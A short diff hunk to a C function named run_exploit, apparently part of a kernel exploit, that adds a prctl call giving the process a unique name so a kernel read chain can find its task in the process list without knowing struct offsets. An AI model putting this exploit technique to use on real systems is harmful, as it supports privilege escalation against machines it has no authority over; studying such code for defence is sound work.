@@ -174,6 +174,9 @@ int run_exploit(int argc, char **argv) {
   (void)argv;
 
   disable_rseq_for_thread();
+  /* Unique comm so the read chain can find this task in the process list
+   * without needing the pid field offset. */
+  prctl(PR_SET_NAME, "glx9z3q", 0, 0, 0);
   set_unbuffer();
   set_limit();
   log_startup_context();
